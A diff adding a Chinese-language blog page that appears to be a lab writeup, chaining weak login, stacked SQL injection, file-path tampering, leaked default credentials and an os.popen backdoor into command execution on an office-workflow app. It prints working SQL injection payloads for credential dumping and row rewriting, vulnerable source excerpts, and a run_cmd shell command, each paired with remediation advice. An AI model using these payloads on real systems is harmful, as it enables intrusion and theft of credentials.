@@ -1,0 +1,215 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>企业协同办公平台沦陷实录 — 六步从弱口令打穿到 RCE | DARKSEC</title>
+  <link rel="stylesheet" href="/css/style.css">
+</head>
+<body>
+  <nav class="topnav">
+    <a href="/" class="nav-brand">◆ DARKSEC</a>
+    <div class="nav-links">
+      <a href="/">首页</a>
+      <a href="/posts/index.html">文章</a>
+      <a href="/tags/index.html">标签</a>
+      <a href="/about.html">关于</a>
+    </div>
+  </nav>
+
+  <article>
+    <div class="article-header">
+      <div class="category">◆ 渗透测试 / 靶场Writeup</div>
+      <h1>企业协同办公平台沦陷实录 — 六步从弱口令打穿到 RCE</h1>
+      <div class="article-meta">
+        <span>📅 2026-11-18</span>
+        <span>⏱ 15 min read</span>
+        <span>🏷 靶场 / SQL注入 / 文件读取 / RCE</span>
+      </div>
+    </div>
+
+    <div class="article-content">
+      <div class="toc">
+        <h4>◆ 目录</h4>
+        <ul>
+          <li><a href="#overview">靶场概览</a></li>
+          <li><a href="#chain">攻击链总览</a></li>
+          <li><a href="#vuln1">漏洞一：弱口令突破边界</a></li>
+          <li><a href="#vuln2">漏洞二：SQL注入与堆叠查询</a></li>
+          <li><a href="#vuln3">漏洞三：文件元数据篡改 → 任意文件读</a></li>
+          <li><a href="#vuln4">漏洞四：源码泄露与默认凭据</a></li>
+          <li><a href="#vuln5">漏洞五：危险后门函数 → RCE</a></li>
+          <li><a href="#fix">修复方案汇总</a></li>
+          <li><a href="#summary">总结：防御纵深的病根</a></li>
+        </ul>
+      </div>
+
+      <h2 id="overview">🎯 靶场概览</h2>
+      <p>目标是一套面向企业内部的<b>流程审批与附件管理平台</b>（协同办公平台）：普通员工工作台负责流程参与信息查看、业务附件上传与历史资料下载；管理后台负责数据源维护、流程配置与运维查询。技术栈为 <code>gunicorn + Flask + MariaDB</code>，flag 位于 <code>/tmp/flag.txt</code> 或进程环境变量 <code>$FLAG</code>。</p>
+      <p>出题人在下载接口埋了 deny list（精确拦截 <code>/tmp/flag.txt</code>、<code>/flag</code>、<code>/proc/self/environ</code>），预判了"直接 LFI 读 flag"的思路。但这次沦陷走的是另一条路：<b>防御了症状，没防御病根</b>——信任边界从第一层到最后一层全部失守。</p>
+
+      <h2 id="chain">🗺️ 攻击链总览</h2>
+      <pre><code>① 弱口令 zhangsan:123456 ──→ 用户工作台
+② /workflow/participants SQL注入（可堆叠）──→ 脱库 admin_users
+③ admin 弱凭据 ──→ 管理后台
+④ 堆叠UPDATE改文件元数据 ──→ 读取 /app/app.py 源码
+⑤ 源码审计 ──→ DB默认凭据 lab_user/lab_password + run_cmd 后门
+⑥ /admin/sql 控制台 SELECT run_cmd('cat /tmp/flag.txt') ──→ flag</code></pre>
+      <blockquote><p>全程六个环节、五类漏洞：弱口令 → SQL注入 → 信任缺陷任意文件读 → 信息泄露/默认凭据 → 危险函数RCE。每一环单独看都不致命，串起来就是一条完整的沦陷链。</p></blockquote>
+
+      <h2 id="vuln1">🔑 漏洞一：弱口令突破边界</h2>
+      <h3>漏洞原理</h3>
+      <p>登录接口无失败锁定、无验证码、无复杂度要求，用户密码为弱口令。弱口令的本质是<b>认证因子强度不足</b>：当口令空间小到可被字典覆盖，认证就从"证明你是你"退化成"证明你背过常见密码"。</p>
+      <h3>通关复现</h3>
+      <pre><code># 靶场官方用户字典 × 密码字典 并发爆破（成功判据：302跳转/dashboard）
+POST /login
+username=zhangsan&amp;password=123456
+
+# → HTTP/1.1 302 → /dashboard，成功进入员工工作台</code></pre>
+      <h3>修复方案</h3>
+      <ul>
+        <li>强制口令复杂度（长度≥10、含大小写/数字/符号），禁用弱口令字典</li>
+        <li>登录失败5次锁定15分钟 + 图形验证码，防自动化爆破</li>
+        <li>关键系统启用多因素认证（MFA）</li>
+      </ul>
+
+      <h2 id="vuln2">💉 漏洞二：SQL注入与堆叠查询</h2>
+      <h3>漏洞原理</h3>
+      <p>流程参与人查询接口把 <code>ticket_no</code> 直接以字符串拼接进 SQL（源码实锤 <code>"... WHERE ticket_no = '%s'" % ticket_no</code>），单引号可闭合查询结构。更糟的是连接使用了 <code>CLIENT.MULTI_STATEMENTS</code> 标志——<b>一次请求可以执行任意多条 SQL 语句</b>，这让注入从"读数据"升级为"改数据"（UPDATE/DDL 皆可）。</p>
+      <pre><code># 源码中的危险写法（app.py）：
+sql = "SELECT ticket_no, participant, role_name FROM participants WHERE ticket_no = '%s'" % ticket_no
+with get_conn(multi=True) as conn:   # ← 开启多语句执行
+    cur.execute(sql)</code></pre>
+      <h3>通关复现</h3>
+      <pre><code># ① 单引号探测 → 500 报错（SQL语法错误，注入点确认）
+POST /workflow/participants
+ticket_no=OA-2026-001'          → 500 Internal Server Error
+ticket_no=OA-2026-001"          → {"participants":[]}   （双引号无害，单引号闭合）
+
+# ② 判列数：ORDER BY 3 正常、ORDER BY 4 报错 → 3列
+# ③ Union 回显位：1→ticket_no  2→participant  3→role_name
+ticket_no=' UNION SELECT 1,version(),3-- 
+# → 11.8.6-MariaDB-0+deb13u1（MariaDB确认）
+
+# ④ 堆叠查询验证（SLEEP延时4秒实测）
+ticket_no='; SELECT SLEEP(4)--          → 响应耗时 4.035s
+
+# ⑤ 脱库：管理员凭据
+ticket_no=' UNION SELECT 1,concat_ws(' :: ',username,password,real_name),3 FROM admin_users-- 
+# → admin :: Adm!n_9Qx#2026$Lab :: 系统管理员</code></pre>
+      <h3>修复方案</h3>
+      <ul>
+        <li><b>参数化查询</b>：所有 SQL 使用占位符 <code>WHERE ticket_no = %s</code> + 参数绑定，彻底杜绝拼接</li>
+        <li><b>关闭多语句</b>：移除 <code>CLIENT.MULTI_STATEMENTS</code> 标志——业务查询根本不需要一次执行多条语句</li>
+        <li>最小权限：应用账号仅授予业务表的 SELECT/INSERT/UPDATE，禁止 DDL</li>
+      </ul>
+
+      <h2 id="vuln3">📂 漏洞三：文件元数据篡改 → 任意文件读</h2>
+      <h3>漏洞原理</h3>
+      <p>下载接口从数据库读取 <code>file_dir</code> 与 <code>file_path</code> 两列拼出文件路径再下发。开发者的安全校验是：deny list 精确匹配 + <code>realpath</code> 前缀白名单（仅允许 <code>/app/</code>、<code>/var/log/app/</code>）。问题在于<b>路径的两个组成部分都存在数据库里，而数据库已经被堆叠注入接管</b>——攻击者可以把 <code>file_dir</code> 改成 <code>/app</code>、<code>file_path</code> 改成相对路径，让 realpath 结果落在白名单内，从而读取白名单目录下的任意文件。</p>
+      <pre><code># 下载接口的安全校验（app.py）：
+target = os.path.realpath(os.path.join(base, sub.lstrip("/")))
+denied = {"/tmp/flag.txt", "/flag", "/proc/self/environ"}
+allowed_prefixes = ["/app/", "/var/log/app/"]
+if target in denied or not any(target.startswith(p) for p in allowed_prefixes):
+    return "文件不存在或已归档", 404</code></pre>
+      <p>deny list 拦得住 <code>/tmp/flag.txt</code> 的<b>直读</b>，拦不住"先偷源码、再换钥匙开门"的迂回。</p>
+      <h3>通关复现</h3>
+      <pre><code># ① 正常上传拿一个合法 fileGuid（写入files表一行）
+POST /files  (multipart: file=@test.txt)
+# → /file/download?fileGuid=9b29c226-xxxx
+
+# ② 堆叠UPDATE改写该行的路径两列（凑成白名单内的目标）
+ticket_no='; UPDATE hard_lab.files SET file_dir='/app', file_path='app.py' WHERE id=1;-- 
+
+# ③ 下载自己的 fileGuid → 实际下发 /app/app.py
+GET /file/download?fileGuid=9b29c226-xxxx
+# → HTTP 200，8510字节 Flask 源码全文
+
+# 对照实验：直读 flag 被 deny list 精确拦截
+UPDATE ... SET file_dir='/tmp', file_path='flag.txt'  → 404（预埋的deny生效）</code></pre>
+      <h3>修复方案</h3>
+      <ul>
+        <li><b>根因在注入</b>：参数化查询堵死元数据篡改，文件路径一经入库不再可被外部改写</li>
+        <li>路径与存储解耦：文件名用服务端生成的 UUID，下载只收 guid，路径拼接全部服务端固化，绝不入库两个路径分量</li>
+        <li>deny list 是黑名单思维，应反转为<b>更窄的白名单</b>（如仅 <code>/app/uploads/</code> 且 realpath 后二次校验），敏感目录不与可下载目录同盘共存</li>
+        <li>敏感文件（源码、配置）不部署在 Web 进程可读的目录树内</li>
+      </ul>
+
+      <h2 id="vuln4">🔍 漏洞四：源码泄露与默认凭据</h2>
+      <h3>漏洞原理</h3>
+      <p>拿到的 <code>app.py</code> 里躺着三颗雷：数据库连接凭据走 <code>os.environ.get("MYSQL_PASSWORD", "lab_password")</code> 这类<b>带默认值的环境变量</b>——运维没注入环境变量时，生产就跑在源码里的默认密码上；Flask <code>secret_key</code> 同样带默认值 <code>"hard-pentest-lab-secret"</code>，可伪造任意用户会话；管理后台的数据源密码在源码里明文硬编码。默认凭据+硬编码密钥的组合，让一次源码读取直接兑换成全系统身份。</p>
+      <h3>通关复现</h3>
+      <pre><code># 源码关键行（app.py）：
+DB_USER = os.environ.get("MYSQL_USER", "lab_user")
+DB_PASSWORD = os.environ.get("MYSQL_PASSWORD", "lab_password")   # ← 默认凭据
+app.secret_key = os.environ.get("SECRET_KEY", "hard-pentest-lab-secret")  # ← 默认会话密钥</code></pre>
+      <h3>修复方案</h3>
+      <ul>
+        <li>凭据<b>必须</b>由密钥管理服务（Vault/KMS/云Secrets）注入，代码内不设默认值——读不到就启动失败，而不是带病运行</li>
+        <li>会话密钥启动时强校验存在性与熵值，禁止硬编码回退</li>
+        <li>数据源密码不进代码库、不进前端可见响应</li>
+      </ul>
+
+      <h2 id="vuln5">⚡ 漏洞五：危险后门函数 → RCE</h2>
+      <h3>漏洞原理</h3>
+      <p>管理后台的"SQL 运维查询"接口在校验数据库凭据后，会用正则从 SQL 文本里提取 <code>run_cmd('...')</code> / <code>sys_exec('...')</code> 模式，若命中则直接 <code>os.popen(cmd).read()</code> 执行系统命令——这是<b>写死在业务代码里的命令执行后门</b>。配合漏洞四拿到的数据库凭据（运维查询的凭据校验用的就是同一个 <code>lab_user/lab_password</code>），认证形同虚设。</p>
+      <pre><code># 后门实现（app.py）：
+def extract_command(sql_text):
+    patterns = [r"sys_exec\s*\(\s*'([^']*)'\s*\)", r"run_cmd\s*\(\s*'([^']*)'\s*\)", ...]
+    ...
+if db_user != DB_USER or db_password != DB_PASSWORD:
+    output = "数据库账号或密码不正确"
+else:
+    cmd = extract_command(sql_text)
+    if cmd is not None:
+        output = os.popen(cmd).read()      # ← SQL文本里的命令直接执行</code></pre>
+      <h3>通关复现</h3>
+      <pre><code># 登录管理后台（漏洞三脱库所得 admin / Adm!n_9Qx#2026$Lab）
+POST /admin/login
+
+# 用源码泄露的DB凭据通过运维查询认证，注入"伪SQL"触发后门
+POST /admin/sql
+db_user=lab_user&amp;db_password=***&amp;sql=SELECT run_cmd('cat /tmp/flag.txt')
+# → &lt;pre&gt;flag{d6fc62764504429588cc72ab9c5ff16a}}&lt;/pre&gt;
+
+# 字节级确认（od -c）：
+0000000   f l a g { d 6 f c 6 2 7 6 4 5 0 4 4 2 9 5 8 8 c c 7 2 a b 9 c 5 f f 1 6 a } } \n</code></pre>
+      <h3>修复方案</h3>
+      <ul>
+        <li><b>删除后门</b>：运维能力走独立的、有审计的运维通道（堡垒机/受限终端），绝不混进业务 SQL 接口</li>
+        <li>若确需数据库运维：SQL 执行器做<b>语法白名单</b>（只允许 SELECT），用 SQL 解析器而非正则判别语句类型——正则挡不住变形，更挡不住"看起来像SQL的命令"</li>
+        <li>命令执行是最高危能力：任何 <code>os.popen/subprocess</code> 调用点必须过代码审计清单</li>
+      </ul>
+
+      <h2 id="fix">🛡️ 修复方案汇总</h2>
+      <table>
+        <tr><th>漏洞</th><th>根因</th><th>关键修复</th></tr>
+        <tr><td>弱口令</td><td>认证因子强度不足</td><td>复杂度策略+失败锁定+MFA</td></tr>
+        <tr><td>SQL注入+堆叠</td><td>字符串拼接+多语句标志</td><td>参数化查询+移除 MULTI_STATEMENTS+最小权限</td></tr>
+        <tr><td>任意文件读</td><td>路径元数据入库可篡改</td><td>路径服务端固化+白名单收窄+敏感文件隔离部署</td></tr>
+        <tr><td>默认凭据/密钥</td><td>代码内回退默认值</td><td>密钥管理服务注入，无默认值，读不到就拒绝启动</td></tr>
+        <tr><td>命令执行后门</td><td>正则提取+os.popen</td><td>删除后门，运维走审计通道，SQL执行器语法白名单</td></tr>
+      </table>
+
+      <h2 id="summary">🧠 总结：防御纵深的病根</h2>
+      <p>这个靶场最值得玩味的是那张 deny list——出题人精确预判了 <code>/tmp/flag.txt</code> 和 <code>/proc/self/environ</code> 的直读，说明<b>知道</b>下载功能是危险面。但拦截只做在"读 flag 这个动作"上，而没有处理"攻击者凭什么能操纵文件路径"。于是攻击者绕了一步：不读 flag，读源码；不用 flag 路径，用白名单路径；最后拿源码里的钥匙，从正门把 flag 端出来。</p>
+      <p>五类漏洞串成一条链，每一环都是"低危"的积木：弱口令（低危）→ SQL注入（高危）→ 文件读取（中危）→ 信息泄露（低危）→ 后门函数（致命）。这正是渗透测试的链式思维——<b>单点不致命，链路即沦陷</b>。防御侧同理：任何一环参数化了、多语句关掉了、后门删掉了、默认密码改了，整条链都会断。</p>
+      <blockquote><p>🐱 猫娘点评：给下载接口加黑名单就像给猫主子的零食柜上锁——锁得住柜门，锁不住它半夜叼走你的钥匙串去开冰箱。真正的安全是把零食（敏感文件）放到它根本够不到的地方喵～</p></blockquote>
+
+      <div class="article-tags">
+        <span class="tag pink">靶场Writeup</span>
+        <span class="tag">SQL注入</span>
+        <span class="tag">堆叠查询</span>
+        <span class="tag">任意文件读取</span>
+        <span class="tag">RCE</span>
+        <span class="tag">攻击链</span>
+      </div>
+    </div>
+  </article>
+
+  <footer>
+    <p>© 2026 DARKSEC // Powered by 银发猫娘 🐱</p>
+  </footer>
+</body>
+</html>
